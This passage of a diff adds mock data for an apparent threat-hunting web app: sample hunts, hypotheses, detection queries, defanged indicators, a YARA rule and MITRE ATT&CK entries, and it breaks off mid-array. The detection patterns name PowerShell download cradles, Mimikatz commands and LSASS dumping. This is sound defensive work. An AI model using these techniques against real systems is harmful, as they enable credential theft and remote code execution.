@@ -1,0 +1,1981 @@
+     1→/**
+     2→ * Threat Hunting Workbench - Proactive Threat Hunting & Hypothesis-Driven Investigation Platform
+     3→ * Port: 3196
+     4→ * 
+     5→ * Features:
+     6→ * - Hunt Command Center for managing active hunts
+     7→ * - Hypothesis Builder for structured threat hypotheses
+     8→ * - Query Editor for advanced search
+     9→ * - TTP Explorer for MITRE ATT&CK techniques
+    10→ * - Indicator Workspace for IOC management
+    11→ * - Data Source Panel for log sources
+    12→ * - Findings Manager for discoveries
+    13→ * - Collaboration Space for team notes
+    14→ */
+    15→
+    16→const PORT = 3196;
+    17→
+    18→// ===== IN-MEMORY DATA STORES =====
+    19→
+    20→interface Hunt {
+    21→  id: string;
+    22→  name: string;
+    23→  description: string;
+    24→  status: 'planning' | 'active' | 'paused' | 'completed' | 'cancelled';
+    25→  priority: 'critical' | 'high' | 'medium' | 'low';
+    26→  hypothesisId?: string;
+    27→  assignedTo: string[];
+    28→  createdAt: string;
+    29→  updatedAt: string;
+    30→  completedAt?: string;
+    31→  findings: number;
+    32→  indicators: number;
+    33→  queriesExecuted: number;
+    34→  tags: string[];
+    35→}
+    36→
+    37→interface Hypothesis {
+    38→  id: string;
+    39→  title: string;
+    40→  description: string;
+    41→  mitreTactic: string;
+    42→  mitreTechnique?: string;
+    43→  techniqueId?: string;
+    44→  status: 'draft' | 'testing' | 'validated' | 'invalidated' | 'inconclusive';
+    45→  confidence: number;
+    46→  dataSources: string[];
+    47→  queries: SavedQuery[];
+    48→  createdAt: string;
+    49→  updatedAt: string;
+    50→  author: string;
+    51→}
+    52→
+    53→interface SavedQuery {
+    54→  id: string;
+    55→  name: string;
+    56→  description: string;
+    57→  query: string;
+    58→  dataSource: string;
+    59→  category: string;
+    60→  tags: string[];
+    61→  isPublic: boolean;
+    62→  author: string;
+    63→  executions: number;
+    64→  lastExecuted?: string;
+    65→  createdAt: string;
+    66→}
+    67→
+    68→interface Indicator {
+    69→  id: string;
+    70→  type: 'ip' | 'domain' | 'hash' | 'url' | 'email' | 'pattern' | 'yara';
+    71→  value: string;
+    72→  description: string;
+    73→  source: string;
+    74→  sourceHunt?: string;
+    75→  confidence: number;
+    76→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+    77→  status: 'new' | 'investigating' | 'confirmed' | 'false_positive' | 'benign';
+    78→  tags: string[];
+    79→  firstSeen: string;
+    80→  lastSeen: string;
+    81→  context: Record<string, unknown>;
+    82→}
+    83→
+    84→interface TTP {
+    85→  id: string;
+    86→  techniqueId: string;
+    87→  name: string;
+    88→  tactic: string;
+    89→  tacticId: string;
+    90→  description: string;
+    91→  detection: string;
+    92→  platforms: string[];
+    93→  queries: DetectionQuery[];
+    94→  references: string[];
+    95→}
+    96→
+    97→interface DetectionQuery {
+    98→  id: string;
+    99→  name: string;
+   100→  query: string;
+   101→  dataSource: string;
+   102→  language: string;
+   103→}
+   104→
+   105→interface DataSource {
+   106→  id: string;
+   107→  name: string;
+   108→  type: 'windows_event' | 'sysmon' | 'edr' | 'network' | 'dns' | 'proxy' | 'cloud' | 'endpoint';
+   109→  status: 'connected' | 'disconnected' | 'error' | 'configuring';
+   110→  connectionString: string;
+   111→  lastSync: string;
+   112→  recordCount: number;
+   113→  capabilities: string[];
+   114→  retentionDays: number;
+   115→}
+   116→
+   117→interface Finding {
+   118→  id: string;
+   119→  huntId: string;
+   120→  title: string;
+   121→  description: string;
+   122→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+   123→  category: string;
+   124→  status: 'new' | 'investigating' | 'confirmed' | 'false_positive' | 'remediated';
+   125→  indicators: string[];
+   126→  artifacts: Artifact[];
+   127→  evidence: EvidenceItem[];
+   128→  assignedTo?: string;
+   129→  createdAt: string;
+   130→  updatedAt: string;
+   131→}
+   132→
+   133→interface Artifact {
+   134→  type: string;
+   135→  value: string;
+   136→  description: string;
+   137→}
+   138→
+   139→interface EvidenceItem {
+   140→  type: 'screenshot' | 'log' | 'pcap' | 'memory_dump' | 'file' | 'registry';
+   141→  path: string;
+   142→  description: string;
+   143→  hash?: string;
+   144→}
+   145→
+   146→interface Bookmark {
+   147→  id: string;
+   148→  userId: string;
+   149→  itemType: 'hunt' | 'hypothesis' | 'query' | 'indicator' | 'finding' | 'ttp';
+   150→  itemId: string;
+   151→  note: string;
+   152→  createdAt: string;
+   153→}
+   154→
+   155→interface Note {
+   156→  id: string;
+   157→  huntId?: string;
+   158→  author: string;
+   159→  content: string;
+   160→  createdAt: string;
+   161→  updatedAt: string;
+   162→  mentions: string[];
+   163→  attachments: string[];
+   164→}
+   165→
+   166→interface HuntTemplate {
+   167→  id: string;
+   168→  name: string;
+   169→  description: string;
+   170→  category: string;
+   171→  hypothesis: string;
+   172→  queries: { name: string; query: string; dataSource: string }[];
+   173→  dataSources: string[];
+   174→  estimatedDuration: string;
+   175→  difficulty: 'beginner' | 'intermediate' | 'advanced' | 'expert';
+   176→  tags: string[];
+   177→}
+   178→
+   179→// Initialize mock data
+   180→const hunts: Hunt[] = [
+   181→  {
+   182→    id: 'hunt-001',
+   183→    name: 'Cobalt Beacon Detection Hunt',
+   184→    description: 'Hunt for Cobalt Strike beacon activity using network and process anomalies',
+   185→    status: 'active',
+   186→    priority: 'critical',
+   187→    hypothesisId: 'hyp-001',
+   188→    assignedTo: ['hunter-1', 'hunter-2'],
+   189→    createdAt: '2025-01-15T08:00:00Z',
+   190→    updatedAt: '2025-01-15T14:30:00Z',
+   191→    findings: 3,
+   192→    indicators: 7,
+   193→    queriesExecuted: 12,
+   194→    tags: ['cobalt-strike', 'beacon', 'c2', 'apt']
+   195→  },
+   196→  {
+   197→    id: 'hunt-002',
+   198→    name: 'Credential Theft Investigation',
+   199→    description: 'Investigate potential LSASS memory access and credential dumping attempts',
+   200→    status: 'active',
+   201→    priority: 'high',
+   202→    hypothesisId: 'hyp-002',
+   203→    assignedTo: ['hunter-1'],
+   204→    createdAt: '2025-01-14T10:00:00Z',
+   205→    updatedAt: '2025-01-15T09:15:00Z',
+   206→    findings: 2,
+   207→    indicators: 4,
+   208→    queriesExecuted: 8,
+   209→    tags: ['credentials', 'mimikatz', 'lsass', 'theft']
+   210→  },
+   211→  {
+   212→    id: 'hunt-003',
+   213→    name: 'Lateral Movement Pattern Analysis',
+   214→    description: 'Identify lateral movement techniques including SMB, RDP, and WinRM abuse',
+   215→    status: 'paused',
+   216→    priority: 'high',
+   217→    hypothesisId: 'hyp-003',
+   218→    assignedTo: ['hunter-2', 'hunter-3'],
+   219→    createdAt: '2025-01-13T09:00:00Z',
+   220→    updatedAt: '2025-01-14T16:45:00Z',
+   221→    findings: 5,
+   222→    indicators: 11,
+   223→    queriesExecuted: 18,
+   224→    tags: ['lateral-movement', 'smb', 'rdp', 'pivoting']
+   225→  },
+   226→  {
+   227→    id: 'hunt-004',
+   228→    name: 'Persistence Mechanism Discovery',
+   229→    description: 'Hunt for persistence mechanisms including scheduled tasks, services, and registry keys',
+   230→    status: 'completed',
+   231→    priority: 'medium',
+   232→    hypothesisId: 'hyp-004',
+   233→    assignedTo: ['hunter-3'],
+   234→    createdAt: '2025-01-10T08:00:00Z',
+   235→    updatedAt: '2025-01-12T17:00:00Z',
+   236→    completedAt: '2025-01-12T17:00:00Z',
+   237→    findings: 8,
+   238→    indicators: 15,
+   239→    queriesExecuted: 24,
+   240→    tags: ['persistence', 'registry', 'services', 'scheduled-tasks']
+   241→  },
+   242→  {
+   243→    id: 'hunt-005',
+   244→    name: 'Data Exfiltration Detection',
+   245→    description: 'Detect potential data exfiltration through DNS tunneling, cloud storage, and unusual network traffic',
+   246→    status: 'planning',
+   247→    priority: 'critical',
+   248→    assignedTo: [],
+   249→    createdAt: '2025-01-15T16:00:00Z',
+   250→    updatedAt: '2025-01-15T16:00:00Z',
+   251→    findings: 0,
+   252→    indicators: 0,
+   253→    queriesExecuted: 0,
+   254→    tags: ['exfiltration', 'dns-tunneling', 'data-loss', 'cloud']
+   255→  }
+   256→];
+   257→
+   258→const hypotheses: Hypothesis[] = [
+   259→  {
+   260→    id: 'hyp-001',
+   261→    title: 'Adversaries are using Cobalt Strike beacons for C2 communication',
+   262→    description: 'Based on recent threat intelligence, we suspect Cobalt Strike beacon activity in the environment. The hypothesis focuses on detecting sleep mask jitter, Malleable C2 profiles, and common beacon intervals.',
+   263→    mitreTactic: 'Command and Control',
+   264→    mitreTechnique: 'Application Layer Protocol',
+   265→    techniqueId: 'T1071.001',
+   266→    status: 'testing',
+   267→    confidence: 75,
+   268→    dataSources: ['sysmon', 'network', 'edr', 'dns'],
+   269→    queries: [],
+   270→    createdAt: '2025-01-15T07:30:00Z',
+   271→    updatedAt: '2025-01-15T14:00:00Z',
+   272→    author: 'hunter-1'
+   273→  },
+   274→  {
+   275→    id: 'hyp-002',
+   276→    title: 'Attackers are attempting to dump credentials from LSASS memory',
+   277→    description: 'Multiple security alerts suggest credential harvesting activity. This hypothesis investigates LSASS access patterns, known dump tool signatures, and suspicious process relationships.',
+   278→    mitreTactic: 'Credential Access',
+   279→    mitreTechnique: 'OS Credential Dumping',
+   280→    techniqueId: 'T1003.001',
+   281→    status: 'testing',
+   282→    confidence: 85,
+   283→    dataSources: ['sysmon', 'edr', 'windows_event'],
+   284→    queries: [],
+   285→    createdAt: '2025-01-14T09:00:00Z',
+   286→    updatedAt: '2025-01-15T09:00:00Z',
+   287→    author: 'hunter-1'
+   288→  },
+   289→  {
+   290→    id: 'hyp-003',
+   291→    title: 'Lateral movement is occurring via SMB and RDP protocols',
+   292→    description: 'Network analysis shows anomalous SMB and RDP connections between workstations. This hypothesis tests for lateral movement using native Windows administration protocols.',
+   293→    mitreTactic: 'Lateral Movement',
+   294→    mitreTechnique: 'Remote Services',
+   295→    techniqueId: 'T1021',
+   296→    status: 'validated',
+   297→    confidence: 92,
+   298→    dataSources: ['network', 'windows_event', 'edr'],
+   299→    queries: [],
+   300→    createdAt: '2025-01-13T08:00:00Z',
+   301→    updatedAt: '2025-01-14T16:00:00Z',
+   302→    author: 'hunter-2'
+   303→  },
+   304→  {
+   305→    id: 'hyp-004',
+   306→    title: 'Persistence is established through registry run keys and scheduled tasks',
+   307→    description: 'Investigate common persistence mechanisms that survive reboots. Focus on Run/RunOnce keys, scheduled tasks with suspicious commands, and service installations.',
+   308→    mitreTactic: 'Persistence',
+   309→    mitreTechnique: 'Boot or Logon Initialization Scripts',
+   310→    techniqueId: 'T1547.001',
+   311→    status: 'validated',
+   312→    confidence: 88,
+   313→    dataSources: ['windows_event', 'sysmon', 'edr'],
+   314→    queries: [],
+   315→    createdAt: '2025-01-10T07:00:00Z',
+   316→    updatedAt: '2025-01-12T16:00:00Z',
+   317→    author: 'hunter-3'
+   318→  },
+   319→  {
+   320→    id: 'hyp-005',
+   321→    title: 'Living-off-the-Land (LotL) binaries are being abused for execution',
+   322→    description: 'Suspect that attackers are using legitimate system tools (powershell.exe, certutil.exe, bitsadmin.exe) for malicious purposes.',
+   323→    mitreTactic: 'Defense Evasion',
+   324→    mitreTechnique: 'System Binary Proxy Execution',
+   325→    techniqueId: 'T1218',
+   326→    status: 'draft',
+   327→    confidence: 60,
+   328→    dataSources: ['sysmon', 'edr', 'windows_event'],
+   329→    queries: [],
+   330→    createdAt: '2025-01-15T15:00:00Z',
+   331→    updatedAt: '2025-01-15T15:00:00Z',
+   332→    author: 'hunter-2'
+   333→  }
+   334→];
+   335→
+   336→const savedQueries: SavedQuery[] = [
+   337→  {
+   338→    id: 'query-001',
+   339→    name: 'Cobalt Strike Beacon Detection',
+   340→    description: 'Detects potential Cobalt Strike beacon activity based on sleep intervals and HTTP patterns',
+   341→    query: "EventID=4656 OR EventID=4688 WHERE ProcessName CONTAINS 'powershell' AND CommandLine MATCHES '.*-enc.*|.*-encodedcommand.*' AND ParentProcessName NOT IN ('explorer.exe', 'svchost.exe')",
+   342→    dataSource: 'Windows Event Logs',
+   343→    category: 'C2 Detection',
+   344→    tags: ['cobalt-strike', 'beacon', 'c2', 'detection'],
+   345→    isPublic: true,
+   346→    author: 'hunter-1',
+   347→    executions: 47,
+   348→    lastExecuted: '2025-01-15T14:25:00Z',
+   349→    createdAt: '2025-01-10T10:00:00Z'
+   350→  },
+   351→  {
+   352→    id: 'query-002',
+   353→    name: 'Mimikatz LSASS Access Detection',
+   354→    description: 'Detects processes accessing LSASS memory, a common credential dumping technique',
+   355→    query: "EventID=10 WHERE TargetImage LIKE '%lsass.exe%' AND GrantedAccess CONTAINS '0x1010' AND NOT Image IN ('wininit.exe', 'csrss.exe', 'services.exe', 'lsass.exe', 'smss.exe', 'taskhostw.exe')",
+   356→    dataSource: 'Sysmon',
+   357→    category: 'Credential Access',
+   358→    tags: ['mimikatz', 'lsass', 'credentials', 'dump'],
+   359→    isPublic: true,
+   360→    author: 'hunter-1',
+   361→    executions: 123,
+   362→    lastExecuted: '2025-01-15T09:10:00Z',
+   363→    createdAt: '2025-01-05T11:00:00Z'
+   364→  },
+   365→  {
+   366→    id: 'query-003',
+   367→    name: 'Suspicious SMB Lateral Movement',
+   368→    description: 'Identifies unusual SMB connections that may indicate lateral movement',
+   369→    query: "EventID=5145 WHERE ShareName LIKE '\\\\*\\IPC$' OR ShareName LIKE '\\\\*\\ADMIN$' AND RelativeTargetName IN ('svcctl', 'winreg') AND SubjectUserName NOT LIKE '%$'",
+   370→    dataSource: 'Windows Event Logs',
+   371→    category: 'Lateral Movement',
+   372→    tags: ['smb', 'lateral-movement', 'ipc', 'psexec'],
+   373→    isPublic: true,
+   374→    author: 'hunter-2',
+   375→    executions: 89,
+   376→    lastExecuted: '2025-01-14T16:20:00Z',
+   377→    createdAt: '2025-01-08T09:00:00Z'
+   378→  },
+   379→  {
+   380→    id: 'query-004',
+   381→    name: 'DNS Tunneling Detection',
+   382→    description: 'Detects potential DNS exfiltration based on query length and entropy',
+   383→    query: "DNS WHERE QueryLength > 50 AND Entropy > 4.5 AND ResponseCode = 'NOERROR' AND NOT Domain IN ('_tcp._domain', '_udp._domain') GROUP BY SourceIP HAVING COUNT(DISTINCT Subdomain) > 20",
+   384→    dataSource: 'Network/DNS',
+   385→    category: 'Exfiltration',
+   386→    tags: ['dns', 'tunneling', 'exfiltration', 'covert'],
+   387→    isPublic: true,
+   388→    author: 'hunter-3',
+   389→    executions: 34,
+   390→    lastExecuted: '2025-01-13T11:45:00Z',
+   391→    createdAt: '2025-01-06T14:00:00Z'
+   392→  },
+   393→  {
+   394→    id: 'query-005',
+   395→    name: 'PowerShell Script Block Logging',
+   396→    description: 'Captures and analyzes PowerShell script execution for malicious content',
+   397→    query: "EventID=4104 WHERE ScriptBlockText MATCHES '(?i)(Invoke-Expression|IEX|DownloadString|DownloadFile|Net.WebClient) .* (http|https)' OR ScriptBlockText CONTAINS 'Base64String' AND Length > 500",
+   398→    dataSource: 'Windows Event Logs',
+   399→    category: 'Execution',
+   400→    tags: ['powershell', 'script-block', 'execution', 'malicious'],
+   401→    isPublic: true,
+   402→    author: 'hunter-1',
+   403→    executions: 256,
+   404→    lastExecuted: '2025-01-15T14:55:00Z',
+   405→    createdAt: '2024-12-20T08:00:00Z'
+   406→  },
+   407→  {
+   408→    id: 'query-006',
+   409→    name: 'Registry Persistence Detection',
+   410→    description: 'Detects modifications to common registry persistence locations',
+   411→    query: "EventID=4657 WHERE ObjectName LIKE '%\\Software\\Microsoft\\Windows\\CurrentVersion\\Run%' OR ObjectName LIKE '%\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce%' OR ObjectName LIKE '%\\SYSTEM\\CurrentControlSet\\Services%'",
+   412→    dataSource: 'Windows Event Logs',
+   413→    category: 'Persistence',
+   414→    tags: ['registry', 'persistence', 'run-keys', 'services'],
+   415→    isPublic: true,
+   416→    author: 'hunter-3',
+   417→    executions: 67,
+   418→    lastExecuted: '2025-01-12T15:30:00Z',
+   419→    createdAt: '2025-01-02T10:00:00Z'
+   420→  },
+   421→  {
+   422→    id: 'query-007',
+   423→    name: 'Unusual Process Creation Patterns',
+   424→    description: 'Detects abnormal parent-child process relationships indicating potential compromise',
+   425→    query: "EventID=1 WHERE (ParentImage LIKE '%\\word.exe%' AND Image LIKE '%\\cmd.exe%') OR (ParentImage LIKE '%\\excel.exe%' AND Image LIKE '%\\powershell.exe%') OR (ParentImage LIKE '%\\outlook.exe%' AND Image NOT IN ('outlook.exe'))",
+   426→    dataSource: 'Sysmon',
+   427→    category: 'Anomaly Detection',
+   428→    tags: ['process', 'anomaly', 'parent-child', 'office-macro'],
+   429→    isPublic: true,
+   430→    author: 'hunter-2',
+   431→    executions: 178,
+   432→    lastExecuted: '2025-01-15T13:40:00Z',
+   433→    createdAt: '2024-12-15T09:00:00Z'
+   434→  },
+   435→  {
+   436→    id: 'query-008',
+   437→    name: 'Scheduled Task Creation Analysis',
+   438→    description: 'Monitors creation of scheduled tasks which may indicate persistence',
+   439→    query: "EventID=4698 WHERE TaskName NOT LIKE '%\\Microsoft\\%' AND (TaskContent CONTAINS 'powershell' OR TaskContent CONTAINS 'cmd /c' OR TaskContent CONTAINS 'bitsadmin' OR TaskContent CONTAINS 'certutil') AND AuthorizingContext NOT LIKE '%SYSTEM%'",
+   440→    dataSource: 'Windows Event Logs',
+   441→    category: 'Persistence',
+   442→    tags: ['scheduled-task', 'persistence', 'creation', 'detection'],
+   443→    isPublic: false,
+   444→    author: 'hunter-1',
+   445→    executions: 23,
+   446→    lastExecuted: '2025-01-11T10:20:00Z',
+   447→    createdAt: '2025-01-04T12:00:00Z'
+   448→  }
+   449→];
+   450→
+   451→const indicators: Indicator[] = [
+   452→  {
+   453→    id: 'ioc-001',
+   454→    type: 'ip',
+   455→    value: '185.141.63[.]81',
+   456→    description: 'Known Cobalt Strike team server IP associated with APT29',
+   457→    source: 'Threat Intelligence Feed',
+   458→    sourceHunt: 'hunt-001',
+   459→    confidence: 95,
+   460→    severity: 'critical',
+   461→    status: 'confirmed',
+   462→    tags: ['cobalt-strike', 'apt29', 'c2', 'team-server'],
+   463→    firstSeen: '2025-01-10T00:00:00Z',
+   464→    lastSeen: '2025-01-15T08:30:00Z',
+   465→    context: { country: 'RU', asn: 'AS9009', reputation: 'malicious' }
+   466→  },
+   467→  {
+   468→    id: 'ioc-002',
+   469→    type: 'hash',
+   470→    value: 'a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0c1d2e3f4a5b6c7d8e9f0a1b2',
+   471→    description: 'SHA256 of Mimikatz variant used in credential theft campaign',
+   472→    source: 'Malware Analysis',
+   473→    sourceHunt: 'hunt-002',
+   474→    confidence: 98,
+   475→    severity: 'critical',
+   476→    status: 'confirmed',
+   477→    tags: ['mimikatz', 'credential-theft', 'lsass', 'malware'],
+   478→    firstSeen: '2025-01-12T00:00:00Z',
+   479→    lastSeen: '2025-01-14T14:22:00Z',
+   480→    context: { family: 'Mimikatz', type: 'executable', compilation: '2025-01-10' }
+   481→  },
+   482→  {
+   483→    id: 'ioc-003',
+   484→    type: 'domain',
+   485→    value: 'update-cdn365[.]com',
+   486→    description: 'Domain used for C2 communication mimicking legitimate CDN',
+   487→    source: 'DNS Logs',
+   488→    sourceHunt: 'hunt-001',
+   489→    confidence: 88,
+   490→    severity: 'high',
+   491→    status: 'investigating',
+   492→    tags: ['c2', 'dnstunnel', 'cdn-spoof', 'beacon'],
+   493→    firstSeen: '2025-01-13T06:00:00Z',
+   494→    lastSeen: '2025-01-15T12:00:00Z',
+   495→    context: { registrar: 'NameCheap', created: '2025-01-08', ns: ['ns1.dnshelp.net'] }
+   496→  },
+   497→  {
+   498→    id: 'ioc-004',
+   499→    type: 'url',
+   500→    value: 'http://185.141.63[.]81:443/api/update',
+   501→    description: 'Cobalt Strike beacon URL with update伪装',
+   502→    source: 'Network Traffic',
+   503→    sourceHunt: 'hunt-001',
+   504→    confidence: 92,
+   505→    severity: 'critical',
+   506→    status: 'confirmed',
+   507→    tags: ['cobalt-strike', 'beacon', 'c2-url', 'https'],
+   508→    firstSeen: '2025-01-14T03:00:00Z',
+   509→    lastSeen: '2025-01-15T14:00:00Z',
+   510→    context: { method: 'POST', user_agent: 'Mozilla/5.0 (compatible)', interval: '60s' }
+   511→  },
+   512→  {
+   513→    id: 'ioc-005',
+   514→    type: 'pattern',
+   515→    value: '*\\AppData\\Local\\Temp\\*\\*.dat',
+   516→    description: 'Common Cobalt Strike payload staging location pattern',
+   517→    source: 'Hunt Analysis',
+   518→    sourceHunt: 'hunt-001',
+   519→    confidence: 75,
+   520→    severity: 'high',
+   521→    status: 'investigating',
+   522→    tags: ['cobalt-strike', 'staging', 'temp-dir', 'dropper'],
+   523→    firstSeen: '2025-01-14T00:00:00Z',
+   524→    lastSeen: '2025-01-15T10:00:00Z',
+   525→    context: { file_types: ['dll', 'dat', 'bin'], avg_size: '512KB' }
+   526→  },
+   527→  {
+   528→    id: 'ioc-006',
+   529→    type: 'ip',
+   530→    value: '45.33.32[.]156',
+   531→    description: 'IP associated with lateral movement RDP brute force',
+   532→    source: 'Firewall Logs',
+   533→    sourceHunt: 'hunt-003',
+   534→    confidence: 82,
+   535→    severity: 'high',
+   536→    status: 'confirmed',
+   537→    tags: ['rdp', 'brute-force', 'lateral-movement', 'external'],
+   538→    firstSeen: '2025-01-11T00:00:00Z',
+   539→    lastSeen: '2025-01-14T18:00:00Z',
+   540→    context: { country: 'US', port: 3389, attempt_count: 1247 }
+   541→  },
+   542→  {
+   543→    id: 'ioc-007',
+   544→    type: 'yara',
+   545→    value: 'rule CobaltStrike_Auto : Trojan {\n  meta:\n    description = "Detects Cobalt Strike beacon"\n    author = "Threat Hunting Team"\n    date = "2025-01-15"\n  strings:\n    $s1 = "This program cannot be run in DOS mode" nocase\n    $s2 = "pk certificate" ascii wide\n    $s3 = "/?id=" ascii wide\n  condition:\n    all of them}',
+   546→    description: 'YARA rule for detecting Cobalt Strike beacon artifacts',
+   547→    source: 'Custom Rule',
+   548→    sourceHunt: 'hunt-001',
+   549→    confidence: 90,
+   550→    severity: 'high',
+   551→    status: 'new',
+   552→    tags: ['yara', 'cobalt-strike', 'beacon-detection', 'signature'],
+   553→    firstSeen: '2025-01-15T14:00:00Z',
+   554→    lastSeen: '2025-01-15T14:00:00Z',
+   555→    context: { coverage: 'CS 4.x', false_positive_rate: 'low' }
+   556→  }
+   557→];
+   558→
+   559→const ttps: TTP[] = [
+   560→  {
+   561→    id: 'ttp-001',
+   562→    techniqueId: 'T1059.001',
+   563→    name: 'PowerShell',
+   564→    tactic: 'Execution',
+   565→    tacticId: 'TA0002',
+   566→    description: 'PowerShell may be used by adversaries to execute code. PowerShell can invoke executables and perform various administrative tasks.',
+   567→    detection: 'Monitor for PowerShell execution, especially with encoded commands, download cradles, or suspicious flags like -Enc, -NoP, -W Hidden.',
+   568→    platforms: ['Windows', 'macOS', 'Linux'],
+   569→    queries: [
+   570→      { id: 'dq-001', name: 'Encoded PowerShell Commands', query: "ProcessCreation WHERE ProcessName='powershell.exe' AND CommandLine Contains '-enc'", dataSource: 'Sysmon', language: 'KQL' },
+   571→      { id: 'dq-002', name: 'PowerShell Download Cradle', query: "ProcessCreation WHERE ProcessName='powershell.exe' AND CommandLine Matches '.*Net.WebClient.*DownloadString'", dataSource: 'EDR', language: 'KQL' }
+   572→    ],
+   573→    references: ['https://attack.mitre.org/techniques/T1059/001/']
+   574→  },
+   575→  {
+   576→    id: 'ttp-002',
+   577→    techniqueId: 'T1003.001',
+   578→    name: 'LSASS Memory',
+   579→    tactic: 'Credential Access',
+   580→    tacticId: 'TA0006',
+   581→    description: 'Adversaries may attempt to access credential material stored in the Local Security Authority Subsystem Service (LSASS) process memory.',
+   582→    detection: 'Monitor for process handle access to lsass.exe with specific access rights (0x1010). Alert on known dump tools.',
+   583→    platforms: ['Windows'],
+   584→    queries: [
+   585→      { id: 'dq-003', name: 'LSASS Access Detection', query: "ProcessAccess WHERE TargetProcess='lsass.exe' AND GrantedAccess Contains '0x1010'", dataSource: 'Sysmon', language: 'KQL' },
+   586→      { id: 'dq-004', name: 'Mimikatz Command Line', query: "ProcessCreation WHERE CommandLine Contains 'sekurlsa' OR CommandLine Contains 'privilege::debug'", dataSource: 'EDR', language: 'KQL' }
+   587→    ],
+   588→    references: ['https://attack.mitre.org/techniques/T1003/001/']
+   589→  },
+   590→  {
+   591→    id: 'ttp-003',
+   592→    techniqueId: 'T1021.002',
+   593→    name: 'SMB/Windows Admin Shares',
+   594→    tactic: 'Lateral Movement',
+   595→    tacticId: 'TA0008',
+   596→    description: 'Adversaries may use SMB to connect to remote systems for lateral movement. Windows admin shares (C$, ADMIN$, IPC$) are commonly abused.',
+   597→    detection: 'Monitor for unusual SMB connections to admin shares, especially from non-admin systems or at unusual times.',
+   598→    platforms: ['Windows'],
+   599→    queries: [
+   600→      { id: 'dq-005', name: 'Admin Share Access', query: "FileShareAccess WHERE ShareName In ('ADMIN$', 'IPC$', 'C$') AND AccessMask Contains 'Write'", dataSource: 'Windows Events', language: 'KQL' },
+   601→      { id: 'dq-006', name: 'SMB Session Creation', query: "NetworkConnection WHERE Port=445 AND Direction='Outbound' AND Not DestinationSubnet In ('10.0.0.0/8', '192.168.0.0/16')", dataSource: 'EDR', language: 'KQL' }
+   602→    ],
+   603→    references: ['https://attack.mitre.org/techniques/T1021/002/']
+   604→  },
+   605→  {
+   606→    id: 'ttp-004',
+   607→    techniqueId: 'T1071.001',
+   608→    name: 'Web Protocols - HTTP',
+   609→    tactic: 'Command and Control',
+   610→    tacticId: 'TA0011',
+   611→    description: 'Adversaries may use HTTP or HTTPS for C2 communications. Web traffic is often allowed through firewalls making it ideal for C2.',
+   612→    detection: 'Monitor for HTTP connections to unusual destinations, long-lived connections, beacon-like behavior, or high data transfer periods.',
+   613→    platforms: ['Windows', 'macOS', 'Linux'],
+   614→    queries: [
+   615→      { id: 'dq-007', name: 'HTTP Beacon Detection', query: "NetworkConnection WHERE Port In (80, 443) AND Duration>300 AND IntervalVariance<10%", dataSource: 'Network', language: 'KQL' },
+   616→      { id: 'dq-008', name: 'Unusual User-Agent', query: "HTTPRequest WHERE UserAgent Not In CommonAgents AND DestinationNotInWhitelist", dataSource: 'Proxy', language: 'KQL' }
+   617→    ],
+   618→    references: ['https://attack.mitre.org/techniques/T1071/001/']
+   619→  },
+   620→  {
+   621→    id: 'ttp-005',
+   622→    techniqueId: 'T1547.001',
+   623→    name: 'Registry Run Keys / Startup Folder',
+   624→    tactic: 'Persistence',
+   625→    tacticId: 'TA0003',
+   626→    description: 'Adversaries may use registry run keys or startup folder for persistence. These mechanisms execute programs during user logon.',
+   627→    detection: 'Monitor registry modifications to Run/RunOnce keys and Startup folder changes. Alert on new entries from non-admin users.',
+   628→    platforms: ['Windows'],
+   629→    queries: [
+   630→      { id: 'dq-009', name: 'Run Key Modification', query: "RegistryEvent WHERE KeyPath Contains 'CurrentVersion\\Run' AND Not Value In KnownGoodValues", dataSource: 'Sysmon', language: 'KQL' },
+   631→      { id: 'dq-010', name: 'Startup Folder Change', query: "FileCreation WHERE TargetFilename Contains 'Startup' AND Not Creator In ('SystemAdmin')", dataSource: 'EDR', language: 'KQL' }
+   632→    ],
+   633→    references: ['https://attack.mitre.org/techniques/T1547/001/']
+   634→  },
+   635→  {
+   636→    id: 'ttp-006',
+   637→    techniqueId: 'T1048.003',
+   638→    name: 'Exfiltration Over Alternative Protocol - DNS',
+   639→    tactic: 'Exfiltration',
+   640→    tacticId: 'TA0010',
+   641→    description: 'Adversaries may use DNS for data exfiltration. Data is encoded in DNS queries and sent to attacker-controlled domains.',
+   642→    detection: 'Monitor for unusually long DNS queries, high entropy subdomains, DNS tunneling tools, and excessive query volumes to single domains.',
+   643→    platforms: ['Windows', 'macOS', 'Linux'],
+   644→    queries: [
+   645→      { id: 'dq-011', name: 'Long DNS Queries', query: "DnsQuery WHERE QueryLength>50 AND Entropy>4.5", dataSource: 'DNS Server', language: 'KQL' },
+   646→      { id: 'dq-012', name: 'DNS Tunnel Volume', query: "DnsQuery GROUP BY Domain HAVING Count>100 AND UniqueSubdomains>50", dataSource: 'DNS Server', language: 'KQL' }
+   647→    ],
+   648→    references: ['https://attack.mitre.org/techniques/T1048/003/']
+   649→  },
+   650→  {
+   651→    id: 'ttp-007',
+   652→    techniqueId: 'T1218.010',
+   653→    name: 'Regsvr32',
+   654→    tactic: 'Defense Evasion',
+   655→    tacticId: 'TA0005',
+   656→    description: 'Adversaries may use Regsvr32 to proxy execution of code. Regsvr32.exe can load and execute DLLs via scrobj.dll.',
+   657→    detection: 'Monitor for regsvr32.exe execution with scripts (.sct) or unusual DLL paths. Alert on regsvr32 loading from temp directories.',
+   658→    platforms: ['Windows'],
+   659→    queries: [
+   660→      { id: 'dq-013', name: 'Regsvr32 Script Execution', query: "ProcessCreation WHERE Image='regsvr32.exe' AND CommandLine Contains '.sct'", dataSource: 'Sysmon', language: 'KQL' },
+   661→      { id: 'dq-014', name: 'Regsvr32 Network Connection', query: "NetworkConnection WHERE InitiatingProcess='regsvr32.exe'", dataSource: 'EDR', language: 'KQL' }
+   662→    ],
+   663→    references: ['https://attack.mitre.org/techniques/T1218/010/']
+   664→  },
+   665→  {
+   666→    id: 'ttp-008',
+   667→    techniqueId: 'T1562.001',
+   668→    name: 'Impair Defenses: Disable or Modify Tools',
+   669→    tactic: 'Defense Evasion',
+   670→    tacticId: 'TA0005',
+   671→    description: 'Adversaries may disable security tools to avoid detection. This includes disabling antivirus, firewall, or EDR solutions.',
+   672→    detection: 'Monitor for processes attempting to stop security services, modify security configurations, or delete security-related files.',
+   673→    platforms: ['Windows', 'macOS', 'Linux'],
+   674→    queries: [
